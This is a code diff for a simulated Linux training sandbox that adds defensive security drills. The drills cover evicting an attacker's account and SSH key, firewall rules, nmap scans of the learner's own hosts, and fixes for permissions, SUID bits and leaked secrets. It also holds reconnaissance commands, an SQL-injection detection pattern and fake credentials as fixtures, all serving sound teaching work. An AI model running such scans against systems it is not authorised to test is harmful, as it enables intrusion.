+        "`sudo pkill -KILL -u sysadmin`, then `sudo deluser --remove-home sysadmin`",
+        ["ssh deploy@bank-web", "sudo pkill -KILL -u sysadmin", "sudo pkill -f 'sshd: sysadmin'", "sudo deluser --remove-home sysadmin", "who", "exit"],
+        w => { const h = host(w, "bank-web"); return !!h && !h.users.sysadmin && !h.procs.some(p => /sysadmin/.test(p.cmd || "") || p.user === "sysadmin"); }, "s1-harden"),
+      D("s1-keys", "Accounts", "The attacker left their SSH key (it ends in `root@kali`) in more than one place. Remove it everywhere",
+        "SSH keys that are allowed to log in live in each account's ~/.ssh/authorized_keys, root's too. Search all of them for the attacker's key, then delete that line.",
+        "`sudo grep -r \"root@kali\" /root /home`, then `sudo sed -i '/root@kali/d' FILE` for each file it finds",
+        ["ssh deploy@bank-web", "sudo grep -r \"root@kali\" /root /home", "sudo sed -i '/root@kali/d' /root/.ssh/authorized_keys", "sudo sed -i '/root@kali/d' /home/support/.ssh/authorized_keys", "sudo rm -rf /home/sysadmin", "sudo grep -r \"root@kali\" /root /home", "exit"],
+        w => !anyFile(host(w, "bank-web"), "authorized_keys", /root@kali/), "s1-keys"),
+      D("s1-support", "Accounts", "The support account had a weak password and admin rights. Lock its password and take away its admin rights",
+        "Locking a password stops password logins for that account. Admin rights come from being in the sudo group.",
+        "`sudo passwd -l support`, then `sudo deluser support sudo` (or `sudo gpasswd -d support sudo`)",
+        ["ssh deploy@bank-web", "sudo passwd -l support", "sudo gpasswd -d support sudo", "groups support", "exit"],
+        w => { const u = (host(w, "bank-web") || { users: {} }).users.support; return !!u && u.pw === null && !u.groups.includes("sudo"); }, "s1-harden"),
+      D("s1-block", "Firewall", "Block the attacker's IP address on the firewall, without locking yourself out",
+        "The firewall reads its rules from the top and uses the FIRST one that matches. A deny added at the bottom comes after \"allow SSH from anywhere\", so it never matches. Put the deny at the top.",
+        "`sudo ufw insert 1 deny from 203.0.113.66`, then `sudo ufw status numbered`. Already added it at the bottom? `sudo ufw delete deny from 203.0.113.66` first",
+        ["ssh deploy@bank-web", "sudo ufw insert 1 deny from 203.0.113.66", "sudo ufw status numbered", "exit"],
+        w => { const h = host(w, "bank-web"); return !!h && h.ufw.on && !Sim.fw.allows(h, 22, ATT) && Sim.fw.allows(h, 22, ME) && Sim.fw.allows(h, 443, ME); }, "s1-harden"),
+      D("s1-nopass", "SSH", "Stop password guessing for good: allow SSH logins with keys only",
+        "Turn off password logins in the SSH server's settings. Ubuntu also reads extra files in /etc/ssh/sshd_config.d, and the first value it finds wins, so check the real result.",
+        "Set `PasswordAuthentication no` in `/etc/ssh/sshd_config` AND in `/etc/ssh/sshd_config.d/50-cloud-init.conf`, then `sudo sshd -t && sudo systemctl reload ssh`, and check with `sudo sshd -T | grep -i passwordauth`",
+        ["ssh deploy@bank-web", "sudo sed -i 's/^#\\?PasswordAuthentication.*/PasswordAuthentication no/' /etc/ssh/sshd_config", "echo 'PasswordAuthentication no' | sudo tee /etc/ssh/sshd_config.d/50-cloud-init.conf", "sudo sshd -t", "sudo systemctl reload ssh", "sudo sshd -T | grep -i passwordauth", "exit"],
+        w => { const h = host(w, "bank-web"); return !!h && /^no$/i.test(Sim.sshd.eff(h).passwordauthentication || ""); }, "s1-harden"),
+      D("s1-web", "Web attacks", "The website was attacked too. In the web server's access log, find the IP address that tried SQL injection (sneaking database commands into the address bar)",
+        "SQL injection requests contain database words like UNION, SELECT or DROP, or a quote mark. Search the access log for them, ignoring upper/lower case.",
+        "`sudo grep -iE \"union|select|drop\" /var/log/nginx/access.log`",
+        ["ssh deploy@bank-web", "sudo grep -iE \"union|select|drop\" /var/log/nginx/access.log", "exit"],
+        (w, H) => out(H, /access\.log/, /198\.51\.100\.23/, "bank-web"), "s0-text"),
+      D("s1-scanner", "Web attacks", "Another address requested lots of pages that don't exist (like /.env and /.git/config): a vulnerability scanner. Find it by counting 404 errors per IP",
+        "In the access log, field 9 is the status code and field 1 is the IP. Keep the 404 lines, print the IP, then count.",
+        "`sudo awk '$9 == 404 {print $1}' /var/log/nginx/access.log | sort | uniq -c | sort -rn`",
+        ["ssh deploy@bank-web", "sudo awk '$9 == 404 {print $1}' /var/log/nginx/access.log | sort | uniq -c | sort -rn", "exit"],
+        (w, H) => out(H, /access\.log/, /185\.220\.101\.4/, "bank-web"), "s0-text")
+    ] });
+
+  /* ================= sec2: map your attack surface with nmap ================= */
+  EX({ id: "sec2", stage: 11, sec: true, tag: "S2", icon: "🛡", title: "Security: scan your own network with nmap", base: [],
+    story: `Attackers start by scanning: they knock on every port to see what answers. Do it to yourself first. Paw Bank has \`edge-web\` (the public website), \`ledger-db\` (the database) and a backup machine somewhere on the private network \`10.40.1.0/24\`. Scan them with **nmap**, find everything the internet can reach that it shouldn't, and close it. You can log in to each one as \`deploy\`. **Only ever scan machines you own or have written permission to test.**`,
+    why: "You can't protect what you don't know is open. A regular scan of your own servers finds forgotten admin panels and databases before attackers do.",
+    note: "Sandbox ready. Try `nmap edge-web` from your laptop.",
+    extra(w) {
+      Sim.ensure.home(w);
+      const web = server(w, "edge-web", { ip: "203.0.113.60", priv: "10.40.1.10", vnet: "pawbank-prod", label: "edge-web (website)" });
+      listen(w, web, "nginx: master process /usr/sbin/nginx -g daemon on;", [80, 443]);
+      nodeUnit(w, web, "old-admin", "/opt/old-admin", 8080, "deploy", "Old admin panel (from the 2024 migration)");
+      listen(w, web, "/usr/bin/prometheus-node-exporter", [9100], { user: "prometheus", banner: { svc: "http", ver: "Prometheus node exporter (Go)" } });
+      const db = server(w, "ledger-db", { ip: "203.0.113.61", priv: "10.40.1.20", vnet: "pawbank-prod", label: "ledger-db (database)" });
+      listen(w, db, "/usr/lib/postgresql/16/bin/postgres -D /var/lib/postgresql/16/main", [5432], { user: "postgres" });
+      listen(w, db, "/usr/bin/redis-server *:6379", [6379], { user: "redis" });
+      nodeUnit(w, db, "dbadmin", "/opt/dbadmin", 15432, "deploy", "Database admin web tool");
+      const bk = server(w, "ledger-backup", { priv: "10.40.1.30", vnet: "pawbank-prod", label: "ledger-backup (private)" });
+      listen(w, bk, "/usr/bin/rsync --daemon --no-detach", [873]);
+      Sim.ensure.etcHosts(w, web, "ledger-db", "10.40.1.20"); Sim.ensure.etcHosts(w, web, "ledger-backup", "10.40.1.30");
+    },
+    drills: [
+      D("s2-first", "Scanning", "Scan edge-web from your laptop and see which ports are open",
+        "nmap with just a name checks the 1,000 most common ports and tells you which ones answer.",
+        "`nmap edge-web`",
+        ["nmap edge-web"], (w, H) => out(H, /^nmap\b(?!.*-sn)/, /(\d+)\/tcp\s+open/, "laptop"), "s2-listening"),
+      D("s2-versions", "Scanning", "Find out which program and version answers on each of edge-web's open ports",
+        "Knowing the software and version tells you what an attacker would look up vulnerabilities for. There's an option for version detection.",
+        "`nmap -sV edge-web`",
+        ["nmap -sV edge-web"], (w, H) => out(H, /^nmap\b.*-sV/, /OpenSSH/), "s2-listening"),
+      D("s2-all", "Scanning", "The normal scan only checks 1,000 ports. Scan ALL 65,535 ports on ledger-db and find the one it missed",
+        "Attackers scan everything. There's a port option that means \"every port\".",
+        "`nmap -p- ledger-db`",
+        ["nmap -p- ledger-db"], (w, H) => out(H, /^nmap\b.*-p\s*-(\s|$)/, /15432\/tcp\s+open/), "s2-listening"),
+      D("s2-sweep", "Scanning", "Find every machine on the private network 10.40.1.0/24. You can only reach it from inside, so scan from edge-web",
+        "A ping scan only asks \"who is there?\" without checking ports. Private addresses (10.x) aren't reachable from the internet, so log in to edge-web first.",
+        "`ssh deploy@edge-web`, then `nmap -sn 10.40.1.0/24`",
+        ["ssh deploy@edge-web", "nmap -sn 10.40.1.0/24", "exit"], (w, H) => out(H, /nmap\b.*-sn/, /10\.40\.1\.30/, "edge-web"), "s2-subnets"),
+      D("s2-dbfw", "Firewall", "ledger-db shows Postgres, Redis and an admin tool to the whole internet. Turn on its firewall so that only SSH is open to the world and Postgres (5432) only accepts edge-web (10.40.1.10)",
+        "Allow SSH first (or you lock yourself out), then allow Postgres only from edge-web's private address, then switch the firewall on. Everything you didn't allow is blocked.",
+        "`sudo ufw allow OpenSSH`, `sudo ufw allow from 10.40.1.10 to any port 5432`, `sudo ufw enable`",
+        ["ssh deploy@ledger-db", "sudo ufw allow OpenSSH", "sudo ufw allow from 10.40.1.10 to any port 5432", "sudo ufw enable", "y", "sudo ufw status", "exit"],
+        w => { const h = host(w, "ledger-db"); return !!h && h.ufw.on && Sim.fw.allows(h, 22, ME) && !Sim.fw.allows(h, 5432, ME) && Sim.fw.allows(h, 5432, "10.40.1.10") && !Sim.fw.allows(h, 6379, ME) && !Sim.fw.allows(h, 15432, ME); }, "s2-subnets"),
+      D("s2-dbadmin", "Services", "Nobody uses the database admin tool on ledger-db any more. Stop it, and make sure it doesn't start again after a reboot",
+        "It runs as a systemd service. One command can stop it now AND disable it for the next boot.",
+        "`sudo systemctl disable --now dbadmin`",
+        ["ssh deploy@ledger-db", "sudo systemctl disable --now dbadmin", "systemctl is-enabled dbadmin", "exit"],
+        w => { const h = host(w, "ledger-db"); return !!h && !unitOn(h, "dbadmin") && !(h.units.dbadmin || {}).enabled; }, "s1-systemd"),
+      D("s2-webfw", "Firewall", "edge-web also shows an old admin panel (8080) and server metrics (9100) to everyone. Turn on its firewall so the internet only reaches SSH, HTTP and HTTPS",
+        "Allow exactly the three things a public website needs, then enable the firewall. The default rule blocks everything else.",
+        "`sudo ufw allow OpenSSH`, `sudo ufw allow 80/tcp`, `sudo ufw allow 443/tcp`, `sudo ufw enable`",
+        ["ssh deploy@edge-web", "sudo ufw allow OpenSSH", "sudo ufw allow 80/tcp", "sudo ufw allow 443/tcp", "sudo ufw enable", "y", "exit"],
+        w => { const h = host(w, "edge-web"); return !!h && h.ufw.on && [22, 80, 443].every(p => Sim.fw.allows(h, p, ME)) && !Sim.fw.allows(h, 8080, ME) && !Sim.fw.allows(h, 9100, ME); }, "s1-harden"),
+      D("s2-verify", "Scanning", "Check your work from the outside: scan ledger-db again from your laptop. Postgres must now show as filtered (blocked)",
+        "Always prove a fix the way an attacker would see it. \"filtered\" means the firewall drops the knock; \"closed\" means nothing listens.",
+        "`nmap -p 22,5432,6379,15432 ledger-db` (after the firewall challenge)",
+        ["ssh deploy@ledger-db", "sudo ufw allow OpenSSH", "sudo ufw allow from 10.40.1.10 to any port 5432", "sudo ufw enable", "y", "exit", "nmap -p 22,5432,6379,15432 ledger-db"],
+        (w, H) => out(H, /^nmap\b.*ledger-db|^nmap\b.*203\.0\.113\.61/, /5432\/tcp\s+filtered/, "laptop"), "s2-subnets")
+    ] });
+
+  /* ================= sec3: secrets and permissions ================= */
+  EX({ id: "sec3", stage: 11, sec: true, tag: "S3", icon: "🛡", title: "Security: secrets, permissions and old access", base: [],
+    story: `An auditor is coming to check \`bank-app\`, the server that runs Paw Bank's app. Before they arrive, find and fix the risky things: secret files anyone can read, a script anyone can change that runs as root, programs with too much power, a password left in a history file, an app running as root, and a former employee who can still log in. Log in with \`ssh deploy@bank-app\`. Fix each problem the **smallest safe way**.`,
+    why: "Most breaches don't need clever hacking: they use a readable password file, a writable root script or an account nobody removed. These checks are the boring work that stops them.",
+    note: "Sandbox ready. `ssh deploy@bank-app` and start with `ls -la /srv/bank`.",
+    extra(w) {
+      Sim.ensure.home(w);
+      const h = server(w, "bank-app", { ip: "203.0.113.70", priv: "10.30.2.10", vnet: "pawbank", label: "bank-app (app server)" });
+      Sim.addUser(w, h, "bank", { shell: "/usr/sbin/nologin", noHome: true }); h.users.bank.home = "/srv/bank";
+      Sim.ensure.user(w, h, "alex", { groups: ["sudo"] }); Sim.ensure.authorize(w, h, "alex", "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIM2xAlexOldLaptopKeyNotRemoved0x1b7 alex@old-laptop");
+      FS.mkdir(h, "/srv/bank", { o: "deploy", g: "deploy", m: 0o755 });
+      FS.write(h, "/srv/bank/.env", "# Paw Bank app settings\nDB_HOST=10.30.2.20\nDB_USER=bank\nDB_PASSWORD=Purr-Vault-2026!\nPAYMENTS_API_KEY=pk_live_sim_7Hq2Lx9Rw4\n", { o: "deploy", g: "deploy", m: 0o644 });
+      FS.write(h, "/srv/bank/README.txt", "Settings are in .env (never commit it).\n", { o: "deploy", g: "deploy", m: 0o644 });
+      FS.write(h, "/home/deploy/.ssh/id_ed25519", "-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAAAMwAAAAtzc2gtZW\nQyNTUxOQAAACBzaW11bGF0ZWQtcHJpdmF0ZS1rZXktZm9yLWV4ZXJjaXNlcw==\n-----END OPENSSH PRIVATE KEY-----\n", { o: "deploy", g: "deploy", m: 0o644 });
+      FS.write(h, "/home/deploy/.bash_history", "cd /srv/bank\nls -la\npsql \"postgres://bank:Purr-Vault-2026!@10.30.2.20/bank\" -c 'select count(*) from accounts'\nsudo systemctl restart bank\ntail -f /var/log/syslog\n", { o: "deploy", g: "deploy", m: 0o600 });
+      FS.mkdir(h, "/opt/scripts", { o: "deploy", g: "deploy", m: 0o755 });
+      FS.write(h, "/opt/scripts/nightly-report.sh", "#!/bin/sh\n# nightly report, runs as root from /etc/cron.d/nightly-report\ndate >> /var/log/nightly-report.log\n", { o: "deploy", g: "deploy", m: 0o777 });
+      FS.write(h, "/etc/cron.d/nightly-report", "# nightly report\n0 2 * * * root /opt/scripts/nightly-report.sh\n");
+      for (const p of ["/usr/bin/passwd", "/usr/bin/sudo", "/usr/bin/su", "/usr/bin/mount"]) FS.write(h, p, "ELF", { m: 0o4755 });
+      FS.write(h, "/usr/local/bin/backup-helper", "ELF", { m: 0o4755 });
+      nodeUnit(w, h, "bank", "/opt/bank", 3000, "root", "Paw Bank app");
+    },
+    drills: [
+      D("s3-look", "Permissions", "Check who is allowed to read the app's secret settings file `/srv/bank/.env`",
+        "The long listing shows permissions as rwx letters for owner, group and everyone else. Look at the last three letters: that's what EVERY user on the server can do.",
+        "`ls -la /srv/bank`",
+        ["ssh deploy@bank-app", "ls -la /srv/bank", "exit"], (w, H) => out(H, /\bls\b.*-\w*l|stat\b/, /-rw-r--r--[^\n]*\.env/, "bank-app"), "s0-perms-procs"),
+      D("s3-env", "Permissions", "Fix it: `.env` should belong to the app's own account `bank`, and nobody else may read it",
+        "Change the owner to bank, then set permissions so only the owner can read and write (600: owner rw, group nothing, others nothing).",
+        "`sudo chown bank:bank /srv/bank/.env`, then `sudo chmod 600 /srv/bank/.env`",
+        ["ssh deploy@bank-app", "sudo chown bank:bank /srv/bank/.env", "sudo chmod 600 /srv/bank/.env", "sudo ls -la /srv/bank", "exit"],
+        w => { const n = FS.get(host(w, "bank-app") || { fs: {} }, "/srv/bank/.env"); return !!n && n.o === "bank" && (n.m & 0o077) === 0; }, "s0-perms-procs"),
+      D("s3-key", "Permissions", "Your private SSH key `~/.ssh/id_ed25519` can be read by every user on the server. Fix it",
+        "A private key must be readable by you alone. SSH itself refuses to use keys that others can read.",
+        "`chmod 600 ~/.ssh/id_ed25519`",
+        ["ssh deploy@bank-app", "chmod 600 ~/.ssh/id_ed25519", "ls -l ~/.ssh", "exit"],
+        w => { const n = FS.get(host(w, "bank-app") || { fs: {} }, "/home/deploy/.ssh/id_ed25519"); return !!n && (n.m & 0o077) === 0; }, "s1-keys"),
+      D("s3-ww", "Permissions", "Find files that ANY user can change (world-writable) under /opt and /srv",
+        "find can search by permission. \"o+w\" means \"others can write\". Limit it to files (-type f).",
+        "`find /opt /srv -type f -perm -o+w`",
+        ["ssh deploy@bank-app", "find /opt -type f -perm -o+w", "exit"], (w, H) => out(H, /find\b.*-perm/, /nightly-report\.sh/, "bank-app"), "s0-perms-procs"),
+      D("s3-script", "Permissions", "root runs `/opt/scripts/nightly-report.sh` every night, and anyone can edit it, so anyone could make root do anything. Fix it",
+        "A script that root runs must be owned by root and writable only by root. 755 means: owner can change it, everyone else can only read and run it.",
+        "`sudo chown root:root /opt/scripts/nightly-report.sh`, then `sudo chmod 755 /opt/scripts/nightly-report.sh`",
+        ["ssh deploy@bank-app", "sudo chown root:root /opt/scripts/nightly-report.sh", "sudo chmod 755 /opt/scripts/nightly-report.sh", "ls -l /opt/scripts", "exit"],
+        w => { const n = FS.get(host(w, "bank-app") || { fs: {} }, "/opt/scripts/nightly-report.sh"); return !!n && n.o === "root" && (n.m & 0o022) === 0; }, "s0-perms-procs"),
+      D("s3-suid", "Permissions", "Some programs always run as root, whoever starts them (the SUID bit). Find them all, and spot the one that isn't a normal system program",
+        "SUID shows as an \"s\" in the permissions and as 4000 in numbers. find can search for it. passwd, sudo, su and mount need it; anything else is suspicious.",
+        "`find / -type f -perm -4000`",
+        ["ssh deploy@bank-app", "sudo find / -type f -perm -4000", "exit"], (w, H) => out(H, /find\b.*-perm\s+[-/]?(4000|u\+s)/, /backup-helper/, "bank-app"), "s0-perms-procs"),
+      D("s3-unsuid", "Permissions", "Remove the SUID bit from `/usr/local/bin/backup-helper`",
+        "chmod can remove one permission without touching the others: \"u-s\" means \"take the s away from the owner\".",
+        "`sudo chmod u-s /usr/local/bin/backup-helper`",
+        ["ssh deploy@bank-app", "sudo chmod u-s /usr/local/bin/backup-helper", "ls -l /usr/local/bin/backup-helper", "exit"],
+        w => { const n = FS.get(host(w, "bank-app") || { fs: {} }, "/usr/local/bin/backup-helper"); return !!n && !(n.m & 0o4000); }, "s0-perms-procs"),
+      D("s3-history", "Secrets", "Someone typed the database password straight into a command. Find it in deploy's shell history",
+        "Bash saves every command you type in ~/.bash_history. Search it for words like pass, postgres or a colon followed by @.",
+        "`grep -n postgres ~/.bash_history`",
+        ["ssh deploy@bank-app", "grep -n postgres ~/.bash_history", "exit"], (w, H) => out(H, /history/, /Purr-Vault/, "bank-app"), "s11-leak"),
+      D("s3-scrub", "Secrets", "Delete that line from the history file. (In real life, also change the password: once written down, treat it as leaked.)",
+        "sed -i can delete every line that matches a pattern, in place.",
+        "`sed -i '/Purr-Vault/d' ~/.bash_history`",
+        ["ssh deploy@bank-app", "sed -i '/Purr-Vault/d' ~/.bash_history", "grep -c Purr ~/.bash_history", "exit"],
+        w => { const t = FS.read(host(w, "bank-app") || { fs: {} }, "/home/deploy/.bash_history"); return t != null && !/Purr-Vault/.test(t); }, "s11-leak"),
+      D("s3-root", "Least privilege", "The bank app runs as root, so a bug in it could take over the whole server. Make it run as the `bank` account instead",
+        "The account a service runs as is the User= line in its unit file. Change it, tell systemd to re-read its files, restart the service, then check which user the process runs as.",
+        "`sudo sed -i 's/^User=root/User=bank/' /etc/systemd/system/bank.service`, `sudo systemctl daemon-reload`, `sudo systemctl restart bank`, `ps aux | grep server.js`",
+        ["ssh deploy@bank-app", "sudo sed -i 's/^User=root/User=bank/' /etc/systemd/system/bank.service", "sudo systemctl daemon-reload", "sudo systemctl restart bank", "ps aux | grep server.js", "exit"],
+        w => { const h = host(w, "bank-app"); return !!h && unitOn(h, "bank") && /^User=bank$/m.test(FS.read(h, "/etc/systemd/system/bank.service") || "") && h.procs.some(p => p.unit === "bank" && p.user === "bank"); }, "s1-systemd"),
+      D("s3-alex", "Accounts", "Alex left the company last month, but their account still exists, with admin rights and an SSH key. Remove Alex's access completely",
+        "Check who has admin rights (the sudo group). Then delete the account and its home folder, which also removes the SSH key inside it.",
+        "`getent group sudo`, then `sudo deluser --remove-home alex`",
+        ["ssh deploy@bank-app", "getent group sudo", "sudo deluser --remove-home alex", "getent group sudo", "exit"],
+        w => { const h = host(w, "bank-app"); return !!h && !h.users.alex && !anyFile(h, "authorized_keys", /alex@old-laptop/); }, "s1-harden")
     ] });
 }
 
@@ -20168,7 +20824,7 @@ const Academy = {
     this.topEl = h("div", { class: "ac-topbar" },
       h("nav", { class: "ac-crumbs", "aria-label": "Breadcrumb" },
         h("button", { class: "ac-link", type: "button", onclick: () => this.leave() }, "Academy"), h("span", { "aria-hidden": "true" }, "/"),
-        h("span", {}, `Stage ${m.stage}: ${Sim.stages[m.stage].title}`), h("span", { "aria-hidden": "true" }, "/"), h("b", {}, m.title)),
+        h("span", {}, m.sec ? "Exercises: Security" : `Stage ${m.stage}: ${Sim.stages[m.stage].title}`), h("span", { "aria-hidden": "true" }, "/"), h("b", {}, m.title)),
       more);
     const page = h("div", { class: "ac-page" }, this.topEl, wrap);
     this.applyWin(); // a detached terminal lives outside the two columns, so place it now the page exists
@@ -21342,18 +21998,22 @@ addEventListener("resize", () => { if (Academy.termEl && Academy.termEl.isConnec
           h("li", {}, h("b", {}, "Stuck?"), " Open the hints one at a time: first a ", h("i", {}, "nudge"), ", then the ", h("i", {}, "tool"), " with blanks, and only then the ", h("i", {}, "answer"), "."),
           h("li", {}, h("b", {}, "Do it again"), " in a fresh sandbox until you don't need the hints."))),
       h("div", { class: "ex-head-stat" }, h("b", {}, String(done)), h("span", {}, `of ${total} challenges solved`), h("div", { class: "ac-bar" }, h("i", { style: `width:${total ? done / total * 100 : 0}%` }))));
-    const cards = Sim.exercises.map(x => {
+    const card = x => {
       const st = Sim.stages.find(s => s.n === x.stage), n = solved(x), all = n === x.tasks.length;
       const concepts = [...new Set(x.tasks.map(d => d.concept))];
-      return h("section", { class: "ac-card ex-card" + (all ? " done" : ""), style: `--hue:${(x.stage * 29 + 230) % 360}` },
-        h("header", { class: "ex-card-h" }, h("span", { class: "ac-stage-n", "aria-hidden": "true" }, String(x.stage)),
-          h("div", {}, h("span", { class: "ac-stage-k" }, `Stage ${x.stage} · ${st ? st.title : ""}`), h("h3", {}, x.title)),
+      return h("section", { class: "ac-card ex-card" + (all ? " done" : "") + (x.sec ? " sec" : ""), style: `--hue:${(x.stage * 29 + 230) % 360}` },
+        h("header", { class: "ex-card-h" }, h("span", { class: "ac-stage-n" + (x.sec ? " sec" : ""), "aria-hidden": "true" }, x.tag || String(x.stage)),
+          h("div", {}, h("span", { class: "ac-stage-k" }, x.sec ? "Security · find it, fix it" : `Stage ${x.stage} · ${st ? st.title : ""}`), h("h3", {}, x.title.replace(/^Security: (.)/, (m, c) => c.toUpperCase()))),
           h("span", { class: "ac-stage-c" + (all ? " done" : "") }, all ? "✓ Done" : `${n}/${x.tasks.length}`)),
         h("div", { class: "ac-stage-bar", "aria-hidden": "true" }, h("i", { style: `width:${n / x.tasks.length * 100}%` })),
         h("div", { class: "ex-concepts" }, concepts.map(c => h("span", { class: "ex-chip" }, c))),
         h("button", { class: "ac-btn " + (all ? "" : "primary"), type: "button", onclick: () => this.open(x.id) }, all ? "Practise again" : n ? "Continue" : "Open the sandbox"));
-    });
-    return h("div", { class: "ex-home" }, head, h("div", { class: "ex-grid" }, cards));
+    };
+    const sec = Sim.exercises.filter(x => x.sec);
+    const secHead = h("div", { class: "ex-sec-head" }, h("h2", {}, "Security: find it, fix it"),
+      h("p", { class: "ac-muted" }, "Hands-on security drills on servers where something is wrong. Read the logs to find who broke in, scan your own network with nmap to see what the internet can reach, and fix risky files and accounts. Everything is in plain English, and it all works the same way on real Linux servers."),
+      h("p", { class: "ex-sec-rule" }, h("b", {}, "The golden rule: "), "only scan, test or investigate machines you own or have written permission to test. Doing it to anyone else's systems can be a crime."));
+    return h("div", { class: "ex-home" }, head, h("div", { class: "ex-grid" }, Sim.exercises.filter(x => !x.sec).map(card)), sec.length ? secHead : null, sec.length ? h("div", { class: "ex-grid" }, sec.map(card)) : null);
   };
   const picker0 = A.picker;
   A.picker = function () {
@@ -21385,9 +22045,9 @@ addEventListener("resize", () => { if (Academy.termEl && Academy.termEl.isConnec
     this.tasksEl = null;
     const st = this.prog.tasks[m.id] || {}, n = m.tasks.filter(d => st[d.id]).length, stage = Sim.stages.find(s => s.n === m.stage), done = this.prog.done[m.id];
     p.append(h("header", { class: "ac-ph" },
-      h("span", { class: "ac-ph-icon", "aria-hidden": "true" }, String(m.stage)),
+      h("span", { class: "ac-ph-icon", "aria-hidden": "true" }, m.tag || String(m.stage)),
       h("div", { class: "ac-ph-main" },
-        h("span", { class: "ac-kicker" }, `Exercises · Stage ${m.stage} · ${stage ? stage.title : ""}`),
+        h("span", { class: "ac-kicker" }, m.sec ? "Exercises · Security" : `Exercises · Stage ${m.stage} · ${stage ? stage.title : ""}`),
         h("h1", {}, m.title),
         h("div", { class: "ac-ph-meta" }, h("span", {}, `${m.tasks.length} challenges`), h("span", {}, "any order"), h("span", { class: "ac-xp" + (done ? " done" : "") }, done ? "✓ Completed" : `${m.xp} XP`)))),
       this.pbarEl = h("div", { class: "ac-pbar", role: "progressbar", "aria-label": "Challenges solved" }, h("i")));
